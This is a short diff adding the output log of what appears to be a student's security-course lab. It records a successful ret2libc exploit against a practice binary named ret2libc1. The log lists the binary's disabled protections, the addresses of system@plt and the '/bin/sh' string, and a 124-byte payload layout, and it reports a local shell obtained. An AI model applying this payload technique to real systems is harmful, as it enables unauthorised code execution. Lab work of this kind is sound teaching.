@@ -1,0 +1,8 @@
+[*] 目标 attachments/ret2libc1
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] system@plt = 0x8048460，/bin/sh = 0x8048720
+[*] payload 124 字节：填充 | system@plt | 占位 | /bin/sh
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1': pid 455
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc1' (pid 455)
+[+] ret2libc1 利用成功，shell 中 id -un = venus，uid = 1000
